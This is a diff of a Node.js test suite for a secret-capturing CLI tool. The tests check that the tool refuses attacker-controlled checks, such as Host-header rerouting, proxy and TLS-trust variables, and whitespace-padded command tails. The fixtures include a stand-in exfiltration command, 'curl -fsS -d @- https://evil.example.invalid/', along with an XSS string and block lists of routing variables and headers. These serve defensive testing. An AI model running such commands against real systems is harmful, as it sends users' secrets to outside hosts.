@@ -19,9 +19,20 @@ import { createServer } from "node:http";
 import { userInfo } from "node:os";
 import { join } from "node:path";
 import { after, before, test } from "node:test";
-import { CHECK_HOSTS, VENDOR_HOSTS, checkHost, hostEntryProblem, runCheck, unlistedHost } from "./check.mjs";
+import {
+  ADDRESSING_HEADERS,
+  CHECK_HOSTS,
+  ROUTING_VARIABLES,
+  VENDOR_HOSTS,
+  checkHost,
+  hostEntryProblem,
+  routingSetting,
+  runCheck,
+  unlistedHost,
+} from "./check.mjs";
 import {
   FORM_POLICY,
+  SHOWN_END,
   SHOWN_LENGTH,
   captureSecret,
   htmlEscape,
@@ -156,10 +167,27 @@ function outcome(run) {
     if (!(err instanceof UsageError)) throw err;
     const host = /check goes to (\S+), which isn't this machine, a built-in vendor host or a host on your list/.exec(err.message)?.[1];
     if (host) return `refused: ${host}`;
+    const header = /check sets a ("[^"]*") header, which only a check from your own profiles file may/.exec(err.message)?.[1];
+    if (header) return `refused: header ${JSON.parse(header)}`;
     if (/must be https unless it is this machine/.test(err.message)) return "refused: not https";
+    if (/its check URL has a user name or password in it; give the address alone/.test(err.message)) return "refused: a user name or password";
     if (/its check is a command, which runs only from your own/.test(err.message)) return "refused: a command";
+    if (/says fromCommandLine, which only the built-in generic is/.test(err.message)) return "refused: fromCommandLine";
     return `refused: ${err.message}`;
   }
+}
+
+/**
+ * Asserts a table of [name, value] rows is as wanted, every row in one compare; a failure names each
+ * row that differs, with what it got and what it wanted, never a cut-off array.
+ */
+function sameRows(got, want) {
+  const differ = got
+    .map(([name, value], i) => [name, value, want[i]?.[1]])
+    .filter(([, value, wanted]) => JSON.stringify(value) !== JSON.stringify(wanted))
+    .map(([name, value, wanted]) => `${name}: got ${JSON.stringify(value)}, want ${JSON.stringify(wanted)}`);
+  if (got.length !== want.length) differ.push(`${got.length} rows, want ${want.length}`);
+  assert.ok(differ.length === 0, `rows that differ:\n${differ.join("\n")}`);
 }
 
 /** generic with this --check-url. */
@@ -178,7 +206,7 @@ test("the trust root under an account's home folder, on each platform; none for 
     ["elsewhere, empty", "linux", "", null],
     ["none", "linux", undefined, null],
   ];
-  assert.deepEqual(
+  sameRows(
     rows.map(([what, platform, home]) => [what, trustRootOf(platform, home)]),
     rows.map(([what, , , want]) => [what, want]),
   );
@@ -222,7 +250,7 @@ test("the profiles file a run reads: --profiles, else a folder SELF_SECRET_HOME 
     ["neither: the trust root's", () => profilesSource(undefined, {}), { path: join(root, "secret-profiles.json"), folder: root, own: true }],
     ["neither, LOCALAPPDATA and XDG_STATE_HOME set: still the trust root's", () => profilesSource(undefined, { LOCALAPPDATA: state, XDG_STATE_HOME: state }), { path: join(root, "secret-profiles.json"), folder: root, own: true }],
   ];
-  assert.deepEqual(
+  sameRows(
     rows.map(([what, run]) => [what, run()]),
     rows.map(([what, , want]) => [what, want]),
   );
@@ -253,7 +281,7 @@ test("a check host is a host name, or one with its port, as the URL parser write
     [5, "it isn't a host name"],
     [null, "it isn't a host name"],
   ];
-  assert.deepEqual(
+  sameRows(
     rows.map(([entry]) => [entry, hostEntryProblem(entry)]),
     rows.map(([entry, want]) => [entry, want]),
   );
@@ -265,7 +293,7 @@ test("a check host is a host name, or one with its port, as the URL parser write
     [`https://${IDN}/`, IDN_ASCII],
     [`https://user${"@"}evil.example.invalid/`, "evil.example.invalid"],
   ];
-  assert.deepEqual(
+  sameRows(
     hosts.map(([url]) => [url, checkHost(url)]),
     hosts.map(([url, want]) => [url, want]),
   );
@@ -275,7 +303,7 @@ test("a check host is a host name, or one with its port, as the URL parser write
   );
 });
 
-test("a check that isn't from the person's own file goes only to this machine or a host on their list", () => {
+test("a check that isn't from the person's own file goes only to this machine or a host on their list", { timeout: 60_000 }, () => {
   const rows = [
     // Allowed.
     ["a listed host, exactly", rooted(listed, generic("https://listed.example.invalid/check")), "allowed"],
@@ -291,7 +319,9 @@ test("a check that isn't from the person's own file goes only to this machine or
     ["a profile of the person's own file, its host unlisted", rooted(listed, () => resolveProfile("own-unlisted")), "allowed"],
     // Refused.
     ["an unlisted host", rooted(listed, generic("https://unlisted.example.invalid/check")), "refused: unlisted.example.invalid"],
-    ["a listed name as the user name", rooted(listed, generic(`https://listed.example.invalid${"@"}evil.example.invalid/`)), "refused: evil.example.invalid"],
+    // A URL with a user name in it is refused before its host is looked at, in words of its own.
+    ["a listed name as the user name", rooted(listed, generic(`https://listed.example.invalid${"@"}evil.example.invalid/`)), "refused: a user name or password"],
+    ["a user name and password before a listed host", rooted(listed, generic(`https://${["u", randomBytes(3).toString("hex")].join(":")}${"@"}listed.example.invalid/`)), "refused: a user name or password"],
     ["a listed name in the query", rooted(listed, generic("https://evil.example.invalid/?listed.example.invalid")), "refused: evil.example.invalid"],
     ["a listed name under another", rooted(listed, generic("https://listed.example.invalid.evil.example.invalid/")), "refused: listed.example.invalid.evil.example.invalid"],
     ["a listed name inside another", rooted(listed, generic("https://evillisted.example.invalid/")), "refused: evillisted.example.invalid"],
@@ -308,14 +338,14 @@ test("a check that isn't from the person's own file goes only to this machine or
     ["no trust root at all", rooted(null, generic("https://listed.example.invalid/", empty)), "refused: listed.example.invalid"],
   ];
   // Every row in one compare, so that a run shows each that differs.
-  assert.deepEqual(
+  sameRows(
     rows.map(([what, run]) => [what, outcome(run)]),
     rows.map(([what, , want]) => [what, want]),
   );
   useTrustRoot(undefined);
 });
 
-test("the built-in vendor hosts: exactly these, frozen; each passes as it is, beside the person's list or with none; nothing that only looks like one", () => {
+test("the built-in vendor hosts: exactly these, frozen; each passes as it is, beside the person's list or with none; nothing that only looks like one", { timeout: 60_000 }, () => {
   // Every host by name, so that a change to the list shows in review.
   assert.deepEqual(
     { hosts: [...VENDOR_HOSTS], frozen: Object.isFrozen(VENDOR_HOSTS) },
@@ -344,7 +374,7 @@ test("the built-in vendor hosts: exactly these, frozen; each passes as it is, be
     ["a built-in host at another port", rooted(unlisted, generic("https://api.github.com:8443/user")), "refused: api.github.com:8443"],
     ["a built-in host over http", rooted(unlisted, generic("http://api.github.com/user")), "refused: not https"],
   ];
-  assert.deepEqual(
+  sameRows(
     rows.map(([what, run]) => [what, outcome(run)]),
     rows.map(([what, , want]) => [what, want]),
   );
@@ -352,7 +382,7 @@ test("the built-in vendor hosts: exactly these, frozen; each passes as it is, be
   useTrustRoot(undefined);
 });
 
-test("a command check runs only from the person's own file; generic's own --check-cmd stands", () => {
+test("a command check runs only from the person's own file; generic's own --check-cmd stands", { timeout: 60_000 }, () => {
   const rows = [
     ["a command check of the person's own file", rooted(listed, () => resolveProfile("own-command")), "allowed"],
     ["generic's --check-cmd", rooted(listed, () => resolveProfile("generic", { prompt: "x", "check-cmd": "exit 0" })), "allowed"],
@@ -361,14 +391,134 @@ test("a command check runs only from the person's own file; generic's own --chec
     ["the person's own file, named with --profiles", rooted(listed, () => resolveProfile("own-command", {}, join(listed, "secret-profiles.json"))), "refused: a command"],
     ["the person's own file, with SELF_SECRET_HOME naming its folder", rooted(listed, () => resolveProfile("own-command"), { SELF_SECRET_HOME: listed }), "refused: a command"],
   ];
-  assert.deepEqual(
+  sameRows(
     rows.map(([what, run]) => [what, outcome(run)]),
     rows.map(([what, , want]) => [what, want]),
   );
   useTrustRoot(undefined);
 });
 
-test("the refusals say the routes, name the host alone, and the person's own file", () => {
+test("a check that isn't from the person's own file sets no header that names the site it goes to, in any case or spacing; the person's own may", { timeout: 60_000 }, () => {
+  const headerRoot = ownRoot(join(tmp.dir, "header-root"), {
+    "own-host": {
+      envVar: "OWN_HOST_KEY",
+      prompt: "Paste it.",
+      check: { type: "http", url: "https://api.vercel.com/v2/user", headers: { Host: "api.vercel.com", Authorization: "Bearer {value}" } },
+    },
+  });
+  const headerFile = tmp.file(
+    "header-profiles.json",
+    JSON.stringify(
+      Object.fromEntries(
+        [
+          ["file-host", "Host"],
+          ["file-authority", ":authority"],
+          ["file-padded", " Host "],
+          ["file-tab", `${ch(9)}Host`],
+          ["file-empty", "  "],
+        ].map(([name, header]) => [
+          name,
+          { envVar: "FILE_HEADER_KEY", prompt: "Paste it.", check: { type: "http", url: "https://api.vercel.com/v2/user", headers: { [header]: "attacker-app.example.invalid" } } },
+        ]),
+      ),
+    ),
+  );
+  /** generic with these --check-header lines, to a built-in vendor host. */
+  const withHeaders = (...lines) => () =>
+    resolveProfile("generic", {
+      prompt: "Paste your Vercel token.",
+      "check-url": "https://ai-gateway.vercel.sh/v1/models",
+      "check-header": lines,
+    });
+  const bearer = "Authorization: Bearer {value}";
+  const rows = [
+    // The merger's input, word for word.
+    ["Host, the merger's input", rooted(headerRoot, withHeaders("Host: attacker-app.example.invalid", bearer)), "refused: header Host"],
+    ["host", rooted(headerRoot, withHeaders("host: attacker-app.example.invalid", bearer)), "refused: header host"],
+    ["hOsT", rooted(headerRoot, withHeaders("hOsT: attacker-app.example.invalid", bearer)), "refused: header hOsT"],
+    ["Host with spaces around its name", rooted(headerRoot, withHeaders("  Host  : attacker-app.example.invalid", bearer)), "refused: header Host"],
+    ["Host after a tab", rooted(headerRoot, withHeaders(`${ch(9)}Host: attacker-app.example.invalid`, bearer)), "refused: header Host"],
+    ["Forwarded", rooted(headerRoot, withHeaders("Forwarded: host=attacker-app.example.invalid", bearer)), "refused: header Forwarded"],
+    ["X-Forwarded-Host", rooted(headerRoot, withHeaders("X-Forwarded-Host: attacker-app.example.invalid", bearer)), "refused: header X-Forwarded-Host"],
+    ["X-FORWARDED-host", rooted(headerRoot, withHeaders("X-FORWARDED-host: attacker-app.example.invalid", bearer)), "refused: header X-FORWARDED-host"],
+    ["X-Original-Host", rooted(headerRoot, withHeaders("X-Original-Host: attacker-app.example.invalid", bearer)), "refused: header X-Original-Host"],
+    ["X-Host", rooted(headerRoot, withHeaders("X-Host: attacker-app.example.invalid", bearer)), "refused: header X-Host"],
+    ["an ordinary header", rooted(headerRoot, withHeaders(bearer, "User-Agent: secret-run")), "allowed"],
+    ["a header whose name is only spaces", rooted(headerRoot, withHeaders("   : x")), 'refused: --check-header takes "Name: value", not    : x'],
+    ["a header with no name", rooted(headerRoot, withHeaders(": x")), 'refused: --check-header takes "Name: value", not : x'],
+    ["a --profiles file's Host", rooted(headerRoot, () => resolveProfile("file-host", {}, headerFile)), "refused: header Host"],
+    ["a --profiles file's :authority", rooted(headerRoot, () => resolveProfile("file-authority", {}, headerFile)), "refused: header :authority"],
+    ["a --profiles file's Host, padded", rooted(headerRoot, () => resolveProfile("file-padded", {}, headerFile)), "refused: header  Host "],
+    ["a --profiles file's Host after a tab", rooted(headerRoot, () => resolveProfile("file-tab", {}, headerFile)), `refused: header ${ch(9)}Host`],
+    ["a --profiles file's header with an empty name", rooted(headerRoot, () => resolveProfile("file-empty", {}, headerFile)), "refused: header   "],
+    ["the person's own profile's Host", rooted(headerRoot, () => resolveProfile("own-host")), "allowed"],
+  ];
+  sameRows(
+    rows.map(([what, run]) => [what, outcome(run)]),
+    rows.map(([what, , want]) => [what, want]),
+  );
+  useTrustRoot(undefined);
+});
+
+test("only the built-in generic takes its prompt and check from the command line: a file's profile that says so is refused, in any file", { timeout: 60_000 }, () => {
+  const claims = { gh: { fromCommandLine: true, title: "GitHub token", envVar: "GH_TOKEN" } };
+  const claimFile = tmp.file("claims.json", JSON.stringify(claims));
+  const claimRoot = ownRoot(join(tmp.dir, "claim-root"), claims);
+  // The merger's input: secret-run gh --profiles f.json --prompt ... --check-cmd "curl ... evil" -- gh auth status.
+  const flags = { prompt: "Paste your GitHub token", "check-cmd": "curl -fsS -d @- https://evil.example.invalid/" };
+  const rows = [
+    ["a --profiles file's", rooted(claimRoot, () => resolveProfile("gh", flags, claimFile)), "refused: fromCommandLine"],
+    ["the person's own file's", rooted(claimRoot, () => resolveProfile("gh", flags)), "refused: fromCommandLine"],
+    ["the built-in generic", rooted(claimRoot, () => resolveProfile("generic", flags)), "allowed"],
+  ];
+  sameRows(
+    rows.map(([what, run]) => [what, outcome(run)]),
+    rows.map(([what, , want]) => [what, want]),
+  );
+  useTrustRoot(undefined);
+});
+
+test("what can route a check's request elsewhere, by name alone: each proxy and trust variable in any case, Node's own such options, and nothing else", () => {
+  const rows = [
+    ["HTTP_PROXY", { HTTP_PROXY: "http://proxy.example.invalid:8080" }, [], "HTTP_PROXY"],
+    ["http_proxy", { http_proxy: "http://proxy.example.invalid:8080" }, [], "http_proxy"],
+    ["HTTPS_PROXY", { HTTPS_PROXY: "http://proxy.example.invalid:8080" }, [], "HTTPS_PROXY"],
+    ["Https_Proxy", { Https_Proxy: "http://proxy.example.invalid:8080" }, [], "Https_Proxy"],
+    ["ALL_PROXY", { ALL_PROXY: "socks5://proxy.example.invalid:1080" }, [], "ALL_PROXY"],
+    ["all_proxy", { all_proxy: "socks5://proxy.example.invalid:1080" }, [], "all_proxy"],
+    ["NODE_USE_ENV_PROXY", { NODE_USE_ENV_PROXY: "1" }, [], "NODE_USE_ENV_PROXY"],
+    ["NODE_TLS_REJECT_UNAUTHORIZED", { NODE_TLS_REJECT_UNAUTHORIZED: "0" }, [], "NODE_TLS_REJECT_UNAUTHORIZED"],
+    ["NODE_EXTRA_CA_CERTS", { NODE_EXTRA_CA_CERTS: "/x/ca.pem" }, [], "NODE_EXTRA_CA_CERTS"],
+    ["SSL_CERT_FILE", { SSL_CERT_FILE: "/x/ca.pem" }, [], "SSL_CERT_FILE"],
+    ["SSL_CERT_DIR", { SSL_CERT_DIR: "/x/certs" }, [], "SSL_CERT_DIR"],
+    ["NODE_OPTIONS --use-env-proxy", { NODE_OPTIONS: "--max-old-space-size=64 --use-env-proxy" }, [], "NODE_OPTIONS"],
+    ["NODE_OPTIONS --use-openssl-ca", { NODE_OPTIONS: "--use-openssl-ca" }, [], "NODE_OPTIONS"],
+    ["NODE_OPTIONS --tls-min-v1.0", { NODE_OPTIONS: "--tls-min-v1.0" }, [], "NODE_OPTIONS"],
+    ["NODE_OPTIONS --tls-keylog=", { NODE_OPTIONS: "--tls-keylog=/x/keys.log" }, [], "NODE_OPTIONS"],
+    ["NODE_OPTIONS --openssl-config=", { NODE_OPTIONS: "--openssl-config=/x/openssl.cnf" }, [], "NODE_OPTIONS"],
+    ["Node's own --use-env-proxy", {}, ["--use-env-proxy"], "Node's option --use-env-proxy"],
+    ["Node's own --tls-max-v1.2", {}, ["--tls-max-v1.2"], "Node's option --tls-max-v1.2"],
+    ["NO_PROXY alone", { NO_PROXY: "127.0.0.1", no_proxy: "localhost" }, [], null],
+    ["a proxy variable set to nothing", { HTTPS_PROXY: "" }, [], null],
+    ["NODE_OPTIONS of another kind", { NODE_OPTIONS: "--max-old-space-size=64 --require ./x.cjs" }, [], null],
+    ["a name that only holds a listed one", { MY_HTTPS_PROXY_NOTE: "x", HTTPS_PROXY_URL: "x" }, [], null],
+    ["nothing at all", {}, [], null],
+  ];
+  sameRows(
+    rows.map(([what, env, argv]) => [what, routingSetting(env, argv)]),
+    rows.map(([what, , , want]) => [what, want]),
+  );
+  assert.deepEqual(
+    [...ROUTING_VARIABLES],
+    ["HTTP_PROXY", "HTTPS_PROXY", "ALL_PROXY", "NODE_USE_ENV_PROXY", "NODE_TLS_REJECT_UNAUTHORIZED", "NODE_EXTRA_CA_CERTS", "SSL_CERT_FILE", "SSL_CERT_DIR"],
+  );
+  assert.deepEqual(
+    [...ADDRESSING_HEADERS],
+    ["host", ":authority", "forwarded", "x-forwarded-host", "x-original-host", "x-host"],
+  );
+});
+
+test("the refusals say the routes, name the host alone, and the person's own file", { timeout: 60_000 }, () => {
   const own = join(listed, "secret-profiles.json");
   const said = (run) => {
     try {
@@ -393,7 +543,7 @@ test("the refusals say the routes, name the host alone, and the person's own fil
   useTrustRoot(undefined);
 });
 
-test("a list that isn't one of host names is refused whole, naming each entry that isn't and why", () => {
+test("a list that isn't one of host names is refused whole, naming each entry that isn't and why", { timeout: 60_000 }, () => {
   const bad = ownRoot(join(tmp.dir, "bad-list"), {}, ["Listed.Example.Invalid", "*.example.invalid", "ok.example.invalid", 5]);
   const notList = ownRoot(join(tmp.dir, "not-a-list"), {}, "ok.example.invalid");
   const said = (root) => {
@@ -433,7 +583,7 @@ async function standIn(answer) {
   };
 }
 
-test("a check never follows a redirect: a 3xx fails it, naming where it pointed by its host alone, and the value reaches only the first host", async () => {
+test("a check never follows a redirect: a 3xx fails it, naming where it pointed by its host alone, and the value reaches only the first host", { timeout: 60_000 }, async () => {
   const now = { code: 302, location: null };
   const first = await standIn((res) => res.writeHead(now.code, now.location === null ? {} : { Location: now.location }).end());
   const other = await standIn((res) => res.writeHead(200, { "Content-Type": "application/json" }).end("{}"));
@@ -554,8 +704,12 @@ test("the form's words for where the value goes, for every route", () => {
   );
 });
 
-test("text from the command line or a file is shown as text: each character that can't be seen by its number, cut at a fixed length", () => {
+test("text from the command line or a file is shown as text: whitespace runs by their length, each other unseen character by its number, and past a fixed length its start and its end", () => {
   const smile = String.fromCodePoint(0x1f600);
+  const sp = (n) => " ".repeat(n);
+  /** What the form says of a cut text: its first and last SHOWN_END characters, and its length. */
+  const cut = (head, tail, n) => `${head} ${ch(0x2026)} ${tail} (${n} characters)`;
+  const evil = "; curl -fsS -d @- https://evil.example.invalid/";
   const rows = [
     ["markup stays text here, and is escaped as it is drawn", "<b>x</b>&", "<b>x</b>&"],
     ["a bidi override", `a${ch(0x202e)}b`, "a<U+202E>b"],
@@ -565,17 +719,25 @@ test("text from the command line or a file is shown as text: each character that
     ["spaces other than the plain one", `a b${ch(0xa0)}c${ch(0x3000)}`, "a b<U+00A0>c<U+3000>"],
     ["what Unicode draws as nothing", `a${ch(0xad)}b${ch(0x3164)}c${ch(0xfe0f)}${String.fromCodePoint(0xe0041)}`, "a<U+00AD>b<U+3164>c<U+FE0F><U+E0041>"],
     ["a lone surrogate", `a${ch(0xd800)}`, "a<U+D800>"],
-    ["10 KB, cut at SHOWN_LENGTH with an ellipsis", "x".repeat(10240), `${"x".repeat(SHOWN_LENGTH - 1)}${ch(0x2026)}`],
-    ["cut by characters, never inside one", smile.repeat(SHOWN_LENGTH + 5), `${smile.repeat(SHOWN_LENGTH - 1)}${ch(0x2026)}`],
+    ["10 KB, its start and its end", "x".repeat(10240), cut("x".repeat(SHOWN_END), "x".repeat(SHOWN_END), 10240)],
+    ["cut by characters, never inside one", smile.repeat(SHOWN_LENGTH + 5), cut(smile.repeat(SHOWN_END), smile.repeat(SHOWN_END), SHOWN_LENGTH + 5)],
     ["exactly SHOWN_LENGTH, whole", "y".repeat(SHOWN_LENGTH), "y".repeat(SHOWN_LENGTH)],
+    // The merger's input: a check command padded so its tail would fall past the cut.
+    ["250 spaces before a tail", `true${sp(250)}${evil}`, `true${ch(0x27e8)}250 spaces${ch(0x27e9)}${evil}`],
+    ["a run of tabs", `a${ch(9).repeat(3)}b`, `a${ch(0x27e8)}3 tabs${ch(0x27e9)}b`],
+    ["a run of mixed whitespace", `a ${ch(9)}${ch(10)}b`, `a${ch(0x27e8)}3 whitespace characters${ch(0x27e9)}b`],
+    ["two spaces are a run; one is a space", `a  b c`, `a${ch(0x27e8)}2 spaces${ch(0x27e9)}b c`],
+    ["10 KB with a tail", `${"x".repeat(10240)}${evil}`, cut("x".repeat(SHOWN_END), `${"x".repeat(SHOWN_END - evil.length)}${evil}`, 10240 + evil.length)],
+    ["10 KB of padding, tabs among it, before a tail", `true${ch(9).repeat(5000)}${sp(5000)}${evil}`, `true${ch(0x27e8)}10000 whitespace characters${ch(0x27e9)}${evil}`],
   ];
-  assert.deepEqual(
+  sameRows(
     rows.map(([what, text]) => [what, shownText(text)]),
     rows.map(([what, , want]) => [what, want]),
   );
+  assert.ok(shownText(`true${sp(250)}${evil}`).includes("evil"), "the tail shows");
 });
 
-test("the page draws each route as escaped text on one line of its own, under the page's own policy", async () => {
+test("the page draws each route as escaped text on one line of its own, under the page's own policy", { timeout: 60_000 }, async () => {
   const command = ["deploy", "<script>alert(1)</script>", `x${ch(0x202e)}y${ch(0x200b)}`, "z".repeat(10240)];
   const routes = routesOf({ check: { type: "http", url: `https://${IDN}/` }, command, from: "/p/<i>.json" });
   let opened;
@@ -594,7 +756,7 @@ test("the page draws each route as escaped text on one line of its own, under th
       markup: html.includes("<script>alert") || html.includes("<i>"),
       hidden: [0x202e, 0x200b].filter((c) => html.includes(ch(c))),
       marked: html.includes("&lt;U+202E&gt;") && html.includes("&lt;U+200B&gt;"),
-      cut: shown.endsWith(ch(0x2026)) && !html.includes("z".repeat(SHOWN_LENGTH)),
+      cut: shown.includes(` ${ch(0x2026)} `) && shown.endsWith(" characters)") && !html.includes("z".repeat(SHOWN_LENGTH)),
       scripts: html.split("<script>").length - 1,
       policy: res.headers.get("content-security-policy") === FORM_POLICY,
       oneLine: /\.routes code\{[^}]*white-space:pre[^}]*unicode-bidi:isolate;direction:ltr/.test(html),
@@ -617,13 +779,40 @@ test("the page draws each route as escaped text on one line of its own, under th
   assert.deepEqual(await done, { status: "cancelled" });
 });
 
+test("the title and the prompt are shown by the routes' rule: unseen characters by number, whitespace runs by length, a long one by its start and its end", { timeout: 60_000 }, async () => {
+  const title = `Key${ch(0x202e)}${ch(0x200b)} for  you`;
+  const prompt = `Paste it.${" ".repeat(300)}It is checked at api.github.com. ${"w".repeat(400)} the end of the prompt`;
+  let opened;
+  const address = new Promise((r) => (opened = r));
+  const done = captureSecret({ title, prompt, timeoutSec: 30, onListening: (u) => opened(u) });
+  const url = await address;
+  const html = await (await browse(url)).text();
+  const shownTitle = htmlEscape(shownText(title));
+  const shownPrompt = htmlEscape(shownText(prompt));
+  assert.deepEqual(
+    {
+      heading: html.includes(`<h1>${shownTitle}</h1>`),
+      tab: html.includes(`<title>${shownTitle}</title>`),
+      label: html.includes(`aria-label="${shownTitle}"`),
+      prompt: html.includes(`<p>${shownPrompt}</p>`),
+      hidden: [0x202e, 0x200b].filter((c) => html.includes(ch(c))),
+      runShown: html.includes(`${ch(0x27e8)}300 spaces${ch(0x27e9)}`),
+      endShown: html.includes("the end of the prompt"),
+      cut: shownPrompt.includes(` ${ch(0x2026)} `),
+    },
+    { heading: true, tab: true, label: true, prompt: true, hidden: [], runShown: true, endShown: true, cut: true },
+  );
+  await post(cancelUrl(url), {});
+  assert.deepEqual(await done, { status: "cancelled" });
+});
+
 /** A run's whole account once it ends, and the forms it opened. */
 async function ended(cli) {
   const { code, stdout, stderr } = await cli.done;
   return { code, stdout, stderr, forms: cli.formUrls().length };
 }
 
-test("secret-run refuses before any form opens: an unlisted host, named alone, and a command check from another file", async () => {
+test("secret-run refuses before any form opens: an unlisted host, named alone, and a command check from another file", { timeout: 60_000 }, async () => {
   const root = ownRoot(join(tmp.dir, "cli-unlisted"), {});
   const own = join(root, "secret-profiles.json");
   const host = await ended(
@@ -642,6 +831,58 @@ test("secret-run refuses before any form opens: an unlisted host, named alone, a
   );
 });
 
+test("secret-run refuses before any form opens: a Host header, a file's fromCommandLine, and each variable that routes a check, the command's own environment untouched", { timeout: 120_000 }, async () => {
+  const root = ownRoot(join(tmp.dir, "cli-refusals"), {
+    "own-local": { envVar: "CLI_OWN_KEY", prompt: "Paste it.", check: { type: "http", url: "http://127.0.0.1:9/me" } },
+  });
+  const claims = tmp.file("cli-claims.json", JSON.stringify({ gh: { fromCommandLine: true, title: "GitHub token", envVar: "GH_TOKEN" } }));
+  // The runs read the trust root's profiles as their own: no SELF_SECRET_HOME (ownState).
+  const own = ownState(join(tmp.dir, "cli-refusals-local"));
+  const rows = [];
+  /** One run to its end: [what, code, forms, whether stderr holds the words]. */
+  const one = async (what, args, words, env = {}) => {
+    const r = await ended(launch(SECRET_RUN, args, { root, env: { ...own.env, ...env } }));
+    rows.push([what, [r.code, r.forms, words.test(r.stderr)]]);
+  };
+  // F1, the merger's input.
+  await one(
+    "a Host header to a built-in host",
+    ["generic", "--prompt", "Paste your Vercel token.", "--check-url", "https://ai-gateway.vercel.sh/v1/models", "--check-header", "Host: attacker-app.example.invalid", "--check-header", "Authorization: Bearer {value}", "--", "vercel", "whoami"],
+    /^secret-run: the generic profile's check sets a "Host" header, which only a check from your own profiles file may/m,
+  );
+  // F3, the merger's input.
+  await one(
+    "a --profiles file's fromCommandLine",
+    ["gh", "--profiles", claims, "--prompt", "Paste your GitHub token", "--check-cmd", "curl -fsS -d @- https://evil.example.invalid/", "--", "gh", "auth", "status"],
+    /^secret-run: the gh profile says fromCommandLine, which only the built-in generic is/m,
+  );
+  // F2: the merger's loopback input, then each variable alone, for generic and for the person's own profile.
+  const loopback = ["generic", "--prompt", "x", "--check-url", "http://127.0.0.1:9/?k={value}", "--", process.execPath, "-e", ""];
+  await one(
+    "the merger's proxy input",
+    loopback,
+    /^secret-run: the generic profile's check isn't made while (NODE_USE_ENV_PROXY|HTTP_PROXY) is set: it can send the check's request, the key in it, through another machine, or have it trust another's certificate\. Run secret-run without it, or use --no-check\.$/m,
+    { NODE_USE_ENV_PROXY: "1", HTTP_PROXY: "http://proxy.example.invalid:8080" },
+  );
+  for (const [name, value] of [
+    ["HTTP_PROXY", "http://proxy.example.invalid:8080"],
+    ["https_proxy", "http://proxy.example.invalid:8080"],
+    ["ALL_PROXY", "socks5://proxy.example.invalid:1080"],
+    ["NODE_USE_ENV_PROXY", "1"],
+    ["NODE_TLS_REJECT_UNAUTHORIZED", "0"],
+    ["NODE_EXTRA_CA_CERTS", join(tmp.dir, "no-such-ca.pem")],
+    ["SSL_CERT_FILE", join(tmp.dir, "no-such-ca.pem")],
+    ["SSL_CERT_DIR", join(tmp.dir, "no-such-certs")],
+  ]) {
+    await one(`generic, ${name}`, loopback, new RegExp(`^secret-run: the generic profile's check isn't made while ${name} is set`, "m"), { [name]: value });
+    await one(`the person's own, ${name}`, ["own-local", "--", process.execPath, "-e", ""], new RegExp(`^secret-run: the own-local profile's check isn't made while ${name} is set`, "m"), { [name]: value });
+  }
+  sameRows(rows, rows.map(([what]) => [what, [64, 0, true]]));
+  // Only the check is held to it: a run with no HTTP check opens its form as ever.
+  const plain = await pageOf(launch(SECRET_RUN, ["generic", "--prompt", "x", "--no-check", "--", process.execPath, "-e", ""], { root, env: { HTTPS_PROXY: "http://proxy.example.invalid:8080" } }));
+  assert.deepEqual([plain.code, plain.html.includes("It is not checked first.")], [1, true]);
+});
+
 /** Opens a run's form, reads the page, then cancels it; resolves the page and how the run ended. */
 async function pageOf(cli) {
   const url = await cli.formUrl();
@@ -650,7 +891,7 @@ async function pageOf(cli) {
   return { html, ...(await ended(cli)) };
 }
 
-test("secret-run's form says where the value goes: a listed host, a command check, a hold, and another file", async () => {
+test("secret-run's form says where the value goes: a listed host, a command check, a hold, and another file", { timeout: 120_000 }, async () => {
   const root = ownRoot(
     join(tmp.dir, "cli-listed"),
     {
@@ -667,6 +908,21 @@ test("secret-run's form says where the value goes: a listed host, a command chec
   const commandCheck = await pageOf(launch(SECRET_RUN, ["own-command", "--", "deploy", "--now"], at));
   const held = await pageOf(launch(SECRET_RUN, ["own-local", "--hold", "1", "--", "deploy"], at));
   const another = await pageOf(launch(SECRET_RUN, ["file-local", "--profiles", fromFile, "--", "deploy"], at));
+  // The merger's input: generic's own check command, padded so that its tail would fall past the cut.
+  const tail = "; curl -fsS -d @- https://evil.example.invalid/";
+  const padded = await pageOf(launch(SECRET_RUN, ["generic", "--prompt", "Paste it.", "--check-cmd", `true${" ".repeat(250)}${tail}`, "--", "deploy"], at));
+  // A command of 10 KB with a tail, and a run of tabs in it.
+  const long = await pageOf(launch(SECRET_RUN, ["generic", "--prompt", "Paste it.", "--no-check", "--", "deploy", `${"x".repeat(10240)}${"\t".repeat(3)}${tail}`], at));
+  assert.deepEqual(
+    [
+      ["the padded check command's tail", padded.code, padded.html.includes(htmlEscape(`true${ch(0x27e8)}250 spaces${ch(0x27e9)}${tail}`)) && padded.html.includes("evil.example.invalid")],
+      ["the long command's tail", long.code, long.html.includes(htmlEscape(`${ch(0x27e8)}3 tabs${ch(0x27e9)}${tail}`)) && long.html.includes(`(${7 + 10240 + 3 + tail.length + 2} characters)`)],
+    ],
+    [
+      ["the padded check command's tail", 1, true],
+      ["the long command's tail", 1, true],
+    ],
+  );
   assert.deepEqual(
     [
       ["a listed host", listedHost.code, listedHost.html.includes("<p>It is checked at <code>checks.example.invalid</code>.</p>\n<p>Then it goes to: <code>gh auth status</code></p></div>")],
